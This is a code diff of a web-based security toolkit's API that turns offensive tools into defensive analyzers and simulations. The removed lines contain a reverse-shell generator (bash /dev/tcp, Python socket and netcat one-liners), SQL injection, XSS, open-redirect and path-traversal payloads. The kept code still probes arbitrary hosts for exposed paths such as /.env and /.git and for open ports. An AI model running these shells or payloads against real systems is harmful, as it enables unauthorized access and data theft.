-        external = [l for l in links if l.startswith('http') and input.target not in l]
-        results = {"url": url, "total_links": len(links), "internal_links": internal[:50], "external_links": external[:50]}
-    except Exception as e:
-        results = {"error": str(e)}
-    
+        response = requests.get(url, timeout=10, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        soup = BeautifulSoup(response.text, 'html.parser')
+        seen = set()
+        internal, external = [], []
+        base_domain = urlparse(url).netloc
+        for tag in soup.find_all('a', href=True):
+            href = urljoin(url, tag['href'])
+            if href in seen:
+                continue
+            seen.add(href)
+            text = tag.get_text(strip=True)[:80]
+            parsed_href = urlparse(href)
+            if parsed_href.netloc == base_domain or not parsed_href.netloc:
+                internal.append({"href": href, "text": text})
+            elif parsed_href.scheme in ('http', 'https'):
+                external.append({"href": href, "text": text})
+        results = {"url": url, "total_links": len(internal) + len(external), "internal_links": internal[:50], "external_links": external[:50], "internal_count": len(internal), "external_count": len(external)}
+    except requests.exceptions.RequestException as e:
+        results = {"url": url, "error": str(e)[:200]}
     return ToolResult(tool_name="link-extractor", target=url, status="completed", results=results)
 
 @api_router.post("/tools/traceroute", response_model=ToolResult)
-async def traceroute(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
+async def traceroute_tool(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("traceroute", input.target, request, user)
-    
-    host = input.target
+    host = input.target.strip()
     try:
-        result = subprocess.run(['traceroute', '-m', '15', host], capture_output=True, text=True, timeout=60)
-        hops = [line.strip() for line in result.stdout.split('\n')[1:] if line.strip()]
-        results = {"host": host, "hops": hops[:15]}
+        result = subprocess.run(['traceroute', '-m', '15', '-w', '2', host], capture_output=True, text=True, timeout=30)
+        hops = []
+        for line in result.stdout.splitlines():
+            if re.match(r'^\s*\d+', line):
+                hops.append(line.strip())
+        results = {"host": host, "hops": hops[:15], "total_hops": len(hops)}
+        if not hops and result.stderr:
+            results["note"] = "Traceroute may not be available in this environment"
+    except FileNotFoundError:
+        results = {"host": host, "error": "Traceroute not installed", "hops": []}
+    except subprocess.TimeoutExpired:
+        results = {"host": host, "error": "Traceroute timed out", "hops": []}
     except Exception as e:
-        results = {"host": host, "error": str(e), "note": "Traceroute may require elevated privileges"}
-    
+        results = {"host": host, "error": str(e)[:200], "hops": []}
     return ToolResult(tool_name="traceroute", target=host, status="completed", results=results)
 
 @api_router.post("/tools/asn-lookup", response_model=ToolResult)
 async def asn_lookup(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("asn-lookup", input.target, request, user)
-    
-    ip = input.target
+    ip = input.target.strip()
     try:
-        response = requests.get(f"https://api.iptoasn.com/v1/as/ip/{ip}", timeout=10)
-        data = response.json()
-        results = {"ip": ip, "asn": data.get("as_number"), "as_name": data.get("as_description"), "country": data.get("as_country_code")}
+        response = requests.get(f"https://ipinfo.io/{ip}/json", timeout=10, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        if response.status_code != 200:
+            results = {"ip": ip, "error": f"API returned HTTP {response.status_code}"}
+        else:
+            try:
+                data = response.json()
+            except ValueError:
+                data = {}
+            org = data.get("org", "Unknown")
+            asn_num = org.split()[0] if org.startswith("AS") else "Unknown"
+            results = {"ip": ip, "asn": asn_num, "org": org, "hostname": data.get("hostname"), "city": data.get("city"), "region": data.get("region"), "country": data.get("country"), "loc": data.get("loc"), "timezone": data.get("timezone")}
     except Exception as e:
-        results = {"error": str(e)}
-    
+        results = {"ip": ip, "error": str(e)[:200]}
     return ToolResult(tool_name="asn-lookup", target=ip, status="completed", results=results)
 
 @api_router.post("/tools/hash-lookup", response_model=ToolResult)
 async def hash_identifier(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("hash-lookup", input.target, request, user)
-    
-    hash_input = input.target
-    length = len(hash_input)
-    possible_types = []
-    
-    if length == 32: possible_types = ["MD5", "MD4", "NTLM"]
-    elif length == 40: possible_types = ["SHA-1"]
-    elif length == 64: possible_types = ["SHA-256", "SHA-3-256"]
-    elif length == 128: possible_types = ["SHA-512", "SHA-3-512"]
-    
-    results = {"hash": hash_input, "length": length, "possible_types": possible_types}
-    return ToolResult(tool_name="hash-lookup", target=hash_input, status="completed", results=results)
+    h = input.target.strip()
+    length = len(h)
+    possible = []
+    confidence = "low"
+    if re.fullmatch(r'[a-fA-F0-9]{32}', h):
+        possible = ["MD5", "MD4", "NTLM"]
+        confidence = "high"
+    elif re.fullmatch(r'[a-fA-F0-9]{40}', h):
+        possible = ["SHA-1"]
+        confidence = "high"
+    elif re.fullmatch(r'[a-fA-F0-9]{64}', h):
+        possible = ["SHA-256", "SHA-3-256"]
+        confidence = "high"
+    elif re.fullmatch(r'[a-fA-F0-9]{128}', h):
+        possible = ["SHA-512", "SHA-3-512"]
+        confidence = "high"
+    elif h.startswith("$2a$") or h.startswith("$2b$") or h.startswith("$2y$"):
+        possible = ["bcrypt"]
+        confidence = "high"
+    elif h.startswith("$6$"):
+        possible = ["SHA-512 crypt"]
+        confidence = "high"
+    elif h.startswith("$5$"):
+        possible = ["SHA-256 crypt"]
+        confidence = "high"
+    elif h.startswith("$1$"):
+        possible = ["MD5 crypt"]
+        confidence = "high"
+    elif re.fullmatch(r'[a-fA-F0-9]+', h):
+        possible = ["Unknown hex hash"]
+        confidence = "low"
+    else:
+        possible = ["Unknown format"]
+        confidence = "low"
+    results = {"hash": h, "length": length, "possible_types": possible, "confidence": confidence}
+    return ToolResult(tool_name="hash-lookup", target=h, status="completed", results=results)
 
 @api_router.post("/tools/cve-search", response_model=ToolResult)
 async def cve_search(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("cve-search", input.target, request, user)
-    
-    query = input.target
+    query = input.target.strip()
     try:
-        response = requests.get(f"https://cve.circl.lu/api/search/{query}", timeout=15)
-        data = response.json()
-        cves = data[:10] if isinstance(data, list) else []
-        results = {"query": query, "cves": cves, "total": len(data) if isinstance(data, list) else 0}
+        response = requests.get(f"https://services.nvd.nist.gov/rest/json/cves/2.0?keywordSearch={requests.utils.quote(query)}&resultsPerPage=10", timeout=15, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        if response.status_code != 200:
+            results = {"query": query, "error": f"NVD API returned HTTP {response.status_code}"}
+        else:
+            try:
+                data = response.json()
+            except ValueError:
+                results = {"query": query, "error": "Invalid JSON from NVD API"}
+                return ToolResult(tool_name="cve-search", target=query, status="completed", results=results)
+            vulns = []
+            for item in data.get("vulnerabilities", [])[:10]:
+                cve = item.get("cve", {})
+                cve_id = cve.get("id", "Unknown")
+                desc = ""
+                for d in cve.get("descriptions", []):
+                    if d.get("lang") == "en":
+                        desc = d.get("value", "")
+                        break
+                # CVSS score
+                metrics = cve.get("metrics", {})
+                cvss_score = None
+                severity = None
+                for key in ["cvssMetricV31", "cvssMetricV30", "cvssMetricV2"]:
+                    if key in metrics and metrics[key]:
+                        cvss_data = metrics[key][0].get("cvssData", {})
+                        cvss_score = cvss_data.get("baseScore")
+                        severity = cvss_data.get("baseSeverity") or metrics[key][0].get("baseSeverity")
+                        break
+                vulns.append({"cve_id": cve_id, "description": desc[:300], "cvss_score": cvss_score, "severity": severity})
+            results = {"query": query, "total_found": len(vulns), "vulnerabilities": vulns}
+    except requests.exceptions.Timeout:
+        results = {"query": query, "error": "NVD API request timed out"}
     except Exception as e:
-        results = {"query": query, "error": str(e)}
-    
+        results = {"query": query, "error": str(e)[:200]}
     return ToolResult(tool_name="cve-search", target=query, status="completed", results=results)
 
 @api_router.post("/tools/banner-grab", response_model=ToolResult)
 async def banner_grabbing(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("banner-grab", input.target, request, user)
-    
-    parts = input.target.split(':')
-    host = parts[0]
-    port = int(parts[1]) if len(parts) > 1 else 80
-    
+    raw = input.target.strip()
+    # Parse host:port or "host port" formats
+    host, port = raw, 80
+    if ':' in raw:
+        parts = raw.split(':')
+        host = parts[0].strip()
+        try:
+            port = int(parts[1].strip())
+        except ValueError:
+            port = 80
+    elif ' ' in raw:
+        parts = raw.split()
+        host = parts[0].strip()
+        try:
+            port = int(parts[1].strip())
+        except (ValueError, IndexError):
+            port = 80
     try:
         sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         sock.settimeout(5)
         sock.connect((host, port))
-        sock.send(b'HEAD / HTTP/1.1\r\nHost: ' + host.encode() + b'\r\n\r\n')
+        sock.send(f'HEAD / HTTP/1.1\r\nHost: {host}\r\n\r\n'.encode())
         banner = sock.recv(1024).decode('utf-8', errors='ignore')
         sock.close()
-        results = {"host": host, "port": port, "banner": banner}
+        results = {"host": host, "port": port, "banner": banner.strip()}
+    except socket.gaierror:
+        results = {"host": host, "port": port, "error": "DNS resolution failed (invalid hostname)"}
+    except ConnectionRefusedError:
+        results = {"host": host, "port": port, "error": "Connection refused (port closed or blocked)"}
     except Exception as e:
-        results = {"host": host, "port": port, "error": str(e)}
-    
-    return ToolResult(tool_name="banner-grab", target=input.target, status="completed", results=results)
+        results = {"host": host, "port": port, "error": str(e)[:200]}
+    return ToolResult(tool_name="banner-grab", target=raw, status="completed", results=results)
 
 @api_router.post("/tools/ping-sweep", response_model=ToolResult)
 async def ping_sweep(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("ping-sweep", input.target, request, user)
-    
-    base_ip = input.target
-    parts = base_ip.split('.')
-    if len(parts) != 4:
-        return ToolResult(tool_name="ping-sweep", target=base_ip, status="error", results={"error": "Invalid IP format"})
-    
-    base = '.'.join(parts[:3])
+    import ipaddress
+    base_ip = input.target.strip()
+    # Normalize: accept "192.168.1.1" or "192.168.1.0/24"
+    try:
+        if '/' not in base_ip:
+            parts = base_ip.split('.')
+            if len(parts) == 4:
+                base_ip = f"{'.'.join(parts[:3])}.0/24"
+            else:
+                return ToolResult(tool_name="ping-sweep", target=base_ip, status="error", results={"error": "Invalid IP format"})
+        network = ipaddress.ip_network(base_ip, strict=False)
+    except ValueError as e:
+        return ToolResult(tool_name="ping-sweep", target=base_ip, status="error", results={"error": str(e)})
     alive = []
-    
-    for i in range(1, 11):
-        ip = f"{base}.{i}"
-        try:
-            result = subprocess.run(['ping', '-c', '1', '-W', '1', ip], capture_output=True, timeout=2)
-            if result.returncode == 0:
-                alive.append(ip)
-        except:
-            pass
-    
-    results = {"network": f"{base}.0/24", "alive_hosts": alive, "scanned": 10}
-    return ToolResult(tool_name="ping-sweep", target=base_ip, status="completed", results=results)
+    hosts_to_check = list(network.hosts())[:20]  # limit to 20
+    for ip in hosts_to_check:
+        ip_str = str(ip)
+        for check_port in [80, 443, 22]:
+            try:
+                s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                s.settimeout(0.5)
+                s.connect((ip_str, check_port))
+                s.close()
+                alive.append({"ip": ip_str, "port": check_port, "service": get_service_name(check_port)})
+                break
+            except Exception:
+                pass
+    results = {"network": str(network), "alive_hosts": alive, "scanned": len(hosts_to_check), "method": "TCP probe (ports 80, 443, 22)"}
+    return ToolResult(tool_name="ping-sweep", target=str(network), status="completed", results=results)
 
-# ========== EXPLOITATION TOOLS (Educational) ==========
+# ========== EXPLOITATION TOOLS (Defensive Analyzers) ==========
 
 @api_router.post("/tools/sqli-test", response_model=ToolResult)
 async def sql_injection_tester(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("sqli-test", input.target, request, user)
-    
+    from urllib.parse import urlparse, parse_qs
     url = input.target
-    payloads = ["'", "\"", "' OR '1'='1", "'; DROP TABLE users;--", "1' AND '1'='1"]
-    results = {"url": url, "tests": [{"payload": p, "test_url": f"{url}?id={p}"} for p in payloads], "warning": "Educational only. Test on authorized systems."}
+    parsed = urlparse(url if url.startswith('http') else f"https://{url}")
+    params = parse_qs(parsed.query)
+    risk_score = 0
+    findings = []
+    patterns = [(r"'", "Single quote (string escape)"), (r"--", "SQL comment marker"), (r";", "Query separator"), (r"(?i)\b(OR|AND)\b\s+\d", "Logical operator with value"), (r"(?i)(UNION|SELECT|INSERT|DELETE|DROP|UPDATE)", "SQL keyword detected")]
+    for param, values in params.items():
+        for value in values:
+            for pattern, label in patterns:
+                if re.search(pattern, value):
+                    risk_score += 1
+                    findings.append({"param": param, "value": value[:50], "issue": label})
+    risk_level = "LOW" if risk_score == 0 else "MEDIUM" if risk_score <= 2 else "HIGH"
+    results = {"url": url, "risk_level": risk_level, "risk_score": risk_score, "findings": findings, "params_analyzed": len(params), "recommendation": "Use parameterized queries, input validation, and ORM protection", "note": "Defensive analysis only — no payloads were sent"}
     return ToolResult(tool_name="sqli-test", target=url, status="completed", results=results)
 
 @api_router.post("/tools/xss-scan", response_model=ToolResult)
 async def xss_scanner(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("xss-scan", input.target, request, user)
-    
+    from urllib.parse import urlparse, parse_qs
     url = input.target
-    payloads = ['<script>alert(1)</script>', '<img src=x onerror=alert(1)>', '"><script>alert(1)</script>']
-    results = {"url": url, "payloads": payloads, "warning": "Educational only."}
+    parsed = urlparse(url if url.startswith('http') else f"https://{url}")
+    params = parse_qs(parsed.query)
+    risk_score = 0
+    findings = []
+    patterns = [(r"<", "HTML tag opening"), (r">", "HTML tag closing"), (r"javascript:", "JS protocol handler"), (r"on\w+\s*=", "Event handler attribute"), (r"<script", "Script tag"), (r"<img", "Image tag (potential onerror)")]
+    for param, values in params.items():
+        for value in values:
+            for pattern, label in patterns:
+                if re.search(pattern, value, re.IGNORECASE):
+                    risk_score += 1
+                    findings.append({"param": param, "value": value[:50], "issue": label})
+    risk_level = "LOW" if risk_score == 0 else "MEDIUM" if risk_score <= 2 else "HIGH"
+    results = {"url": url, "risk_level": risk_level, "risk_score": risk_score, "findings": findings, "recommendation": "Use output encoding (HTML/JS escaping), sanitize inputs, apply CSP headers", "note": "Defensive analysis only — no payloads were injected"}
     return ToolResult(tool_name="xss-scan", target=url, status="completed", results=results)
 
 @api_router.post("/tools/dir-bruteforce", response_model=ToolResult)
 async def directory_bruteforcer(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("dir-bruteforce", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
-    common_dirs = ['admin', 'login', 'dashboard', 'api', 'backup', 'config', 'uploads']
-    found = []
-    for d in common_dirs:
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="dir-bruteforce", target=input.target, status="error", results=validated)
+    url = validated["url"].rstrip('/')
+    paths = ['/admin', '/login', '/dashboard', '/api', '/config', '/backup', '/.env', '/test', '/uploads', '/.git', '/wp-admin', '/phpmyadmin', '/panel', '/console', '/docs', '/swagger']
+    details = []
+    exposed = []
+    for path in paths:
+        full_url = f"{url}{path}"
         try:
-            r = requests.head(f"{url}/{d}", timeout=3)
-            if r.status_code < 400:
-                found.append({"path": f"/{d}", "status": r.status_code})
-        except:
-            pass
-    
-    results = {"url": url, "found_directories": found, "tested": len(common_dirs)}
+            r = requests.head(full_url, timeout=4, allow_redirects=False, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+            status = r.status_code
+            if status == 200:
+                exposed.append(full_url)
+                details.append({"path": path, "status": status, "risk": "HIGH — publicly accessible"})
+            elif status in (401, 403):
+                details.append({"path": path, "status": status, "risk": "MEDIUM — exists but protected"})
+            elif status in (301, 302):
+                details.append({"path": path, "status": status, "risk": "LOW — redirect"})
+            else:
+                details.append({"path": path, "status": status, "risk": "LOW — not found"})
+        except Exception:
+            details.append({"path": path, "status": "error", "risk": "UNKNOWN"})
+    results = {"base_url": url, "found_exposed": exposed, "total_tested": len(paths), "details": details}
     return ToolResult(tool_name="dir-bruteforce", target=url, status="completed", results=results)
 
 @api_router.post("/tools/cors-scan", response_model=ToolResult)
 async def cors_misconfiguration_scanner(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("cors-scan", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="cors-scan", target=input.target, status="error", results=validated)
+    url = validated["url"]
     try:
-        r = requests.get(url, headers={'Origin': 'https://evil.com'}, timeout=10)
-        acao = r.headers.get('Access-Control-Allow-Origin', '')
-        vulnerable = acao == '*' or acao == 'https://evil.com'
-        results = {"url": url, "acao": acao, "vulnerable": vulnerable}
+        r = requests.get(url, headers={'Origin': 'https://evil-test.com', 'User-Agent': 'YN-CyberToolkit/2.0'}, timeout=10, verify=True)
+        acao = r.headers.get('Access-Control-Allow-Origin', 'NOT SET')
+        acac = r.headers.get('Access-Control-Allow-Credentials', 'NOT SET')
+        risk_score = 0
+        findings = []
+        if acao == '*':
+            risk_score += 40
+            findings.append("Wildcard ACAO (*) — allows any origin")
+        if acao == 'https://evil-test.com':
+            risk_score += 60
+            findings.append("Origin reflected — server echoes attacker origin")
+        if acac.lower() == 'true' and acao != 'NOT SET':
+            risk_score += 30
+            findings.append("Credentials allowed with permissive ACAO")
+        risk_level = "LOW" if risk_score <= 20 else "MEDIUM" if risk_score <= 50 else "HIGH"
+        results = {"url": url, "acao": acao, "acac": acac, "risk_level": risk_level, "risk_score": risk_score, "findings": findings}
+    except requests.exceptions.SSLError:
+        results = {"url": url, "error": "SSL verification failed"}
     except Exception as e:
-        results = {"error": str(e)}
-    
+        results = {"url": url, "error": str(e)[:200]}
     return ToolResult(tool_name="cors-scan", target=url, status="completed", results=results)
 
 @api_router.post("/tools/open-redirect", response_model=ToolResult)
 async def open_redirect_scanner(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("open-redirect", input.target, request, user)
-    
+    from urllib.parse import urlparse, parse_qs
     url = input.target
-    payloads = ['//evil.com', 'https://evil.com', '/\\evil.com']
-    results = {"url": url, "test_payloads": [f"{url}?redirect={p}" for p in payloads], "warning": "Educational only"}
+    parsed = urlparse(url if url.startswith('http') else f"https://{url}")
+    params = parse_qs(parsed.query)
+    redirect_keywords = ["redirect", "url", "next", "return", "returnUrl", "returnTo", "continue", "goto", "dest", "destination", "redir", "redirect_uri"]
+    findings = []
+    risk = "LOW"
+    for param in params:
+        if param.lower() in [k.lower() for k in redirect_keywords]:
+            value = params[param][0]
+            findings.append({"parameter": param, "value": value[:100], "issue": "Redirect parameter detected"})
+            if value.startswith("http"):
+                risk = "HIGH"
+            elif value.startswith("//"):
+                risk = "MEDIUM"
+            else:
+                risk = "LOW" if risk == "LOW" else risk
+    results = {"url": url, "risk_level": risk, "findings": findings, "redirect_params_found": len(findings), "recommendation": "Validate redirect URLs against an allowlist of trusted domains", "note": "Defensive analysis only — no redirect exploitation attempted"}
     return ToolResult(tool_name="open-redirect", target=url, status="completed", results=results)
 
 @api_router.post("/tools/lfi-test", response_model=ToolResult)
 async def lfi_tester(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("lfi-test", input.target, request, user)
-    
+    from urllib.parse import urlparse, parse_qs
     url = input.target
-    payloads = ['../../../etc/passwd', '....//....//etc/passwd']
-    results = {"url": url, "payloads": payloads, "warning": "Educational only"}
+    parsed = urlparse(url if url.startswith('http') else f"https://{url}")
+    params = parse_qs(parsed.query)
+    findings = []
+    risk_score = 0
+    lfi_patterns = [(r"\.\./", "Directory traversal pattern"), (r"\.\.", "Parent directory reference"), (r"etc/passwd", "Sensitive file reference"), (r"boot\.ini", "Windows system file reference"), (r"%2e%2e", "URL-encoded traversal"), (r"php://", "PHP stream wrapper"), (r"file://", "File protocol")]
+    for param, values in params.items():
+        for value in values:
+            for pattern, label in lfi_patterns:
+                if re.search(pattern, value, re.IGNORECASE):
+                    risk_score += 1
+                    findings.append({"param": param, "value": value[:60], "issue": label})
+    risk_level = "LOW" if risk_score == 0 else "MEDIUM" if risk_score <= 2 else "HIGH"
+    results = {"url": url, "risk_level": risk_level, "risk_score": risk_score, "findings": findings, "recommendation": "Restrict file access to safe directories, validate and sanitize all file path inputs", "note": "Defensive analysis only — no file access was attempted"}
     return ToolResult(tool_name="lfi-test", target=url, status="completed", results=results)
 
 @api_router.post("/tools/jwt-analyzer", response_model=ToolResult)
 async def jwt_analyzer(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("jwt-analyzer", input.target, request, user)
-    
-    token = input.target
+    token = input.target.strip()
     parts = token.split('.')
     if len(parts) != 3:
-        return ToolResult(tool_name="jwt-analyzer", target=token, status="error", results={"error": "Invalid JWT"})
-    
+        return ToolResult(tool_name="jwt-analyzer", target=token[:50], status="error", results={"error": "Invalid JWT format — must have 3 dot-separated parts"})
     try:
         header = json.loads(base64.urlsafe_b64decode(parts[0] + '=='))
-        payload = json.loads(base64.urlsafe_b64decode(parts[1] + '=='))
-        vulnerabilities = []
-        if header.get('alg') == 'none':
-            vulnerabilities.append("Algorithm 'none' - signature not required!")
-        results = {"header": header, "payload": payload, "vulnerabilities": vulnerabilities}
+        payload_data = json.loads(base64.urlsafe_b64decode(parts[1] + '=='))
+        score = 100
+        findings = []
+        alg = header.get('alg', 'unknown')
+        if alg == 'none':
+            score = 0
+            findings.append("CRITICAL: Algorithm 'none' — signature not required")
+        elif alg in ('HS256', 'HS384', 'HS512'):
+            score -= 10
+            findings.append(f"Symmetric algorithm ({alg}) — weaker than RSA/EC")
+        elif alg in ('RS256', 'RS384', 'RS512', 'ES256', 'ES384', 'ES512'):
+            score += 5
+        exp = payload_data.get('exp')
+        if exp:
+            if exp < int(time.time()):
+                score -= 30
+                findings.append("Token is EXPIRED")
+            else:
+                remaining = (exp - int(time.time())) / 3600
+                if remaining > 8760:
+                    score -= 15
+                    findings.append(f"Very long expiry: {remaining:.0f} hours")
+        else:
+            score -= 20
+            findings.append("Missing 'exp' claim — token never expires")
+        if not payload_data.get('iss'):
+            score -= 5
+            findings.append("Missing 'iss' (issuer) claim")
+        if not payload_data.get('aud'):
+            score -= 5
+            findings.append("Missing 'aud' (audience) claim")
+        if payload_data.get('role') == 'admin' or payload_data.get('admin') is True or payload_data.get('is_admin') is True:
+            score -= 15
+            findings.append("Admin/elevated privileges detected in claims")
+        score = max(0, min(100, score))
+        risk = "LOW" if score >= 80 else "MEDIUM" if score >= 50 else "HIGH"
+        results = {"header": header, "payload": payload_data, "findings": findings, "security_score": score, "risk_level": risk, "recommendation": "Use RS256+, set short expiry, include iss/aud/exp claims"}
     except Exception as e:
-        results = {"error": str(e)}
-    
+        results = {"error": f"Failed to decode JWT: {str(e)[:100]}"}
     return ToolResult(tool_name="jwt-analyzer", target=token[:50], status="completed", results=results)
 
 @api_router.post("/tools/payload-encoder", response_model=ToolResult)
 async def payload_encoder(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("payload-encoder", input.target, request, user)
-    
-    payload = input.target
-    results = {
-        "original": payload,
-        "base64": base64.b64encode(payload.encode()).decode(),
-        "url_encoded": requests.utils.quote(payload),
-        "hex": payload.encode().hex(),
-        "unicode": ''.join(f'\\u{ord(c):04x}' for c in payload)
-    }
-    return ToolResult(tool_name="payload-encoder", target=payload, status="completed", results=results)
+    import html as html_mod
+    import urllib.parse
+    text = input.target
+    results = {"original": text, "url_encoded": urllib.parse.quote(text), "base64": base64.b64encode(text.encode()).decode(), "html_encoded": html_mod.escape(text), "hex": text.encode().hex(), "unicode_escaped": ''.join(f'\\u{ord(c):04x}' for c in text), "note": "All encodings are safe, reversible text transformations"}
+    return ToolResult(tool_name="payload-encoder", target=text[:50], status="completed", results=results)
 
 @api_router.post("/tools/reverse-shell", response_model=ToolResult)
-async def reverse_shell_generator(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
+async def reverse_shell_simulator(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("reverse-shell", input.target, request, user)
-    
-    parts = input.target.split(':')
-    ip = parts[0]
-    port = parts[1] if len(parts) > 1 else '4444'
-    
-    shells = {
-        "bash": f"bash -i >& /dev/tcp/{ip}/{port} 0>&1",
-        "python": f"python -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"{ip}\",{port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
-        "netcat": f"nc -e /bin/sh {ip} {port}",
+    mode = input.options.get("mode", "explain") if input.options else "explain"
+    results = {
+        "mode": mode,
+        "concept": "A reverse shell is a technique where a target system initiates an outbound connection to an attacker-controlled server, giving the attacker remote command-line access.",
+        "simulation_flow": [
+            {"step": 1, "action": "Attacker sets up listener (simulated)", "status": "SIMULATED"},
+            {"step": 2, "action": "Target system initiates outbound connection (simulated)", "status": "SIMULATED"},
+            {"step": 3, "action": "Security engine detects suspicious outbound traffic", "status": "DETECTED"},
+            {"step": 4, "action": "Connection BLOCKED by firewall policy", "status": "BLOCKED"},
+        ],
+        "defense": {
+            "firewall": "Block unknown outbound connections on non-standard ports",
+            "monitoring": "Detect unusual shell-like traffic patterns (netcat, bash, powershell)",
+            "best_practice": "Disable unused remote execution services, apply least-privilege access",
+            "ids_rule": "Alert on outbound connections to uncommon ports from server processes",
+        },
+        "risk_level": "HIGH",
+        "warning": "EDUCATIONAL SIMULATION ONLY — No real connections were made. No commands were executed."
     }
-    results = {"ip": ip, "port": port, "shells": shells, "warning": "For authorized testing only!"}
-    return ToolResult(tool_name="reverse-shell", target=input.target, status="completed", results=results)
+    return ToolResult(tool_name="reverse-shell", target="simulation", status="completed", results=results)
 
 @api_router.post("/tools/clickjacking", response_model=ToolResult)
 async def clickjacking_tester(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("clickjacking", input.target, request, user)
-    
-    url = input.target if input.target.startswith('http') else f"https://{input.target}"
+    validated = _validate_url(input.target)
+    if "error" in validated:
+        return ToolResult(tool_name="clickjacking", target=input.target, status="error", results=validated)
+    url = validated["url"]
     try:
-        r = requests.head(url, timeout=10)
-        xfo = r.headers.get('X-Frame-Options', '')
-        csp = r.headers.get('Content-Security-Policy', '')
-        vulnerable = not xfo and 'frame-ancestors' not in csp
-        results = {"url": url, "x_frame_options": xfo or "NOT SET", "vulnerable": vulnerable, "poc_iframe": f'<iframe src="{url}"></iframe>'}
+        r = requests.get(url, timeout=10, headers={"User-Agent": "YN-CyberToolkit/2.0"})
+        xfo = r.headers.get('X-Frame-Options', 'MISSING')
+        csp = r.headers.get('Content-Security-Policy', 'MISSING')
+        risk_score = 0
+        findings = []
+        if xfo == 'MISSING':
+            risk_score += 40
+            findings.append("X-Frame-Options header not set")
+        elif xfo.upper() == 'DENY':
+            findings.append("X-Frame-Options: DENY (strong protection)")
+        elif xfo.upper() == 'SAMEORIGIN':
+            risk_score += 10
+            findings.append("X-Frame-Options: SAMEORIGIN (partial protection)")
+        if 'frame-ancestors' not in csp:
+            risk_score += 40
+            findings.append("CSP frame-ancestors directive missing")
+        else:
+            findings.append("CSP frame-ancestors present")
+        risk_level = "LOW" if risk_score <= 20 else "MEDIUM" if risk_score <= 60 else "HIGH"
+        results = {"url": url, "x_frame_options": xfo, "content_security_policy": csp[:200], "risk_level": risk_level, "risk_score": risk_score, "findings": findings, "recommendation": "Add 'Content-Security-Policy: frame-ancestors none' and 'X-Frame-Options: DENY'"}
     except Exception as e:
-        results = {"error": str(e)}
-    
+        results = {"url": url, "error": str(e)[:200]}
     return ToolResult(tool_name="clickjacking", target=url, status="completed", results=results)
 
 # ========== STRESS TESTING (Simulated) ==========
@@ -1291,15 +1612,25 @@ async def clickjacking_tester(input: ToolInput, request: Request, user: dict = D
 @api_router.post("/tools/stress-simulate", response_model=ToolResult)
 async def stress_test_simulate(input: ToolInput, request: Request, user: dict = Depends(get_optional_user)):
     await execute_tool("stress-simulate", input.target, request, user)
-    
+    import random
     target = input.target
-    results = {
-        "target": target,
-        "status": "SIMULATED",
-        "warning": "STRESS TESTING IS EDUCATIONAL ONLY. Never attack systems without authorization.",
-        "simulated_requests": 100,
-        "simulated_duration": "5s"
-    }
+    try:
+        req_count = int(input.options.get("requests", 1000)) if input.options else 1000
+    except (ValueError, TypeError):
+        req_count = 1000
+    req_count = min(max(req_count, 10), 10000)
+    capacity = 2000
+    rand_factor = 0.8 + random.random() * 0.4
+    cpu = min(100, (req_count / capacity) * 100 * rand_factor)
+    ram = min(16, 1 + req_count * 0.002)
+    response_delay = round(100 + cpu * 20)
+    if cpu > 90:
+        status_label = "CRITICAL"
+    elif cpu > 70:
+        status_label = "WARNING"
+    else:
+        status_label = "STABLE"
+    results = {"target": target, "requests_simulated": req_count, "cpu_load_percent": round(cpu, 1), "ram_usage_gb": round(ram, 2), "response_delay_ms": response_delay, "system_status": status_label, "warning": "SIMULATION ONLY — No real traffic was generated. All values are computed estimates."}
     return ToolResult(tool_name="stress-simulate", target=target, status="completed", results=results)
 
 # ========== PHISHING SIMULATION ==========
